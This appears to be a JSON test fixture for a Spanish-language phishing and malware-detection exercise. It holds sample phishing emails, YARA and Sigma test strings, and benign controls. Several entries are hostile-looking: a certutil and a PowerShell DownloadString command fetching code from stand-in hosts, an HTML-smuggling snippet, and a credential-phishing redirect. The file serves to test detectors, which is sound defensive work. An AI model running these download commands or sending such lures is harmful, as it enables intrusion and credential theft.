@@ -1,0 +1,92 @@
+{
+  "challenge": "reto-01-phishing-avanzado",
+  "mitre": ["T1566.002", "T1566.001", "T1036.007"],
+  "emlCases": [
+    {
+      "id": "reto01-open-redirect",
+      "expected": "positive",
+      "expectedFindings": ["open-redirect-url", "reply-domain-mismatch"],
+      "raw": "From: Facturacion <avisos@portal-clientes.example>\r\nReply-To: cobros@tercero-externo.invalid\r\nSubject: Factura pendiente de revision\r\nMIME-Version: 1.0\r\nContent-Type: text/html; charset=\"utf-8\"\r\n\r\n<p>Revisa tu documento aqui: <a href=\"https://portal-clientes.example/out?redirect=https://roba-claves.invalid/login\">Ver factura</a></p>"
+    },
+    {
+      "id": "reto01-display-name-spoofing",
+      "expected": "positive",
+      "expectedFindings": ["display-name-spoofing", "spf-fail"],
+      "raw": "From: \"Soporte Microsoft\" <alertas@soporte-seguridad.invalid>\r\nAuthentication-Results: mx.local; spf=softfail\r\nSubject: Alerta de inicio de sesion\r\nMIME-Version: 1.0\r\nContent-Type: text/html; charset=\"utf-8\"\r\n\r\n<p>Actividad inusual detectada en tu cuenta.</p>"
+    },
+    {
+      "id": "reto01-double-extension-html",
+      "expected": "positive",
+      "expectedFindings": ["double-extension-attachment", "suspicious-attachment"],
+      "raw": "From: RRHH <rrhh@empresa.example>\r\nSubject: Documento de nomina\r\nMIME-Version: 1.0\r\nContent-Type: multipart/mixed; boundary=\"R1\"\r\n\r\n--R1\r\nContent-Type: text/plain; charset=\"utf-8\"\r\n\r\nAdjunto documento.\r\n--R1\r\nContent-Type: text/html; name=\"factura_2026.pdf.html\"\r\nContent-Disposition: attachment; filename=\"factura_2026.pdf.html\"\r\nContent-Transfer-Encoding: base64\r\n\r\nPGh0bWw+PGJvZHk+Rm9ybTwvYm9keT48L2h0bWw+\r\n--R1--"
+    }
+  ],
+  "yaraCases": [
+    {
+      "id": "reto02-html-smuggling",
+      "expected": "match",
+      "expectedRule": "html_smuggling_pattern",
+      "payloadParts": ["<script>const b = atob(", "'QQ=='); const f = new Blob([b]); URL.createObjectURL(f);</script>"]
+    },
+    {
+      "id": "reto02-lolbin-certutil",
+      "expected": "match",
+      "expectedRule": "windows_lolbins_downloader",
+      "payloadParts": ["certutil.exe ", "-urlcache -split -f https://payload.invalid/a.bin"]
+    },
+    {
+      "id": "reto05-benign-admin-ps",
+      "expected": "no_match",
+      "payloadParts": ["Get-Process | Sort-Object CPU -Descending | Select-Object -First 10"]
+    }
+  ],
+  "windowsSigmaCases": [
+    {
+      "id": "reto03-ps-webclient",
+      "expected": "match",
+      "event": {
+        "recordId": 9001,
+        "eventId": 4104,
+        "channel": "Microsoft-Windows-PowerShell/Operational",
+        "message": "(New-Object System.Net.WebClient).DownloadString('https://drop.invalid/s.ps1')"
+      }
+    },
+    {
+      "id": "reto03-task-appdata",
+      "expected": "match",
+      "event": {
+        "recordId": 9002,
+        "eventId": 106,
+        "channel": "Microsoft-Windows-TaskScheduler/Operational",
+        "message": "Task registered: C:\\Users\\user\\AppData\\Roaming\\UpdateHelper\\run.cmd"
+      }
+    },
+    {
+      "id": "reto04-log-clear",
+      "expected": "match",
+      "event": {
+        "recordId": 9003,
+        "eventId": 104,
+        "channel": "System",
+        "message": "The System log file was cleared."
+      }
+    },
+    {
+      "id": "reto05-benign-4104",
+      "expected": "no_match",
+      "event": {
+        "recordId": 9004,
+        "eventId": 4104,
+        "channel": "Microsoft-Windows-PowerShell/Operational",
+        "message": "Get-WinEvent -ListLog Application | Select-Object RecordCount"
+      }
+    }
+  ],
+  "negativeEmlControls": [
+    {
+      "id": "reto05-legit-urgent-utm",
+      "expected": "negative",
+      "raw": "From: Universidad <noticias@universidad.example>\r\nSubject: Recordatorio urgente: entrega de proyecto hoy\r\nMIME-Version: 1.0\r\nContent-Type: text/plain; charset=\"utf-8\"\r\n\r\nConsulta el calendario academico en https://universidad.example/calendario?utm_source=boletin&utm_campaign=semestre03"
+    }
+  ]
+}
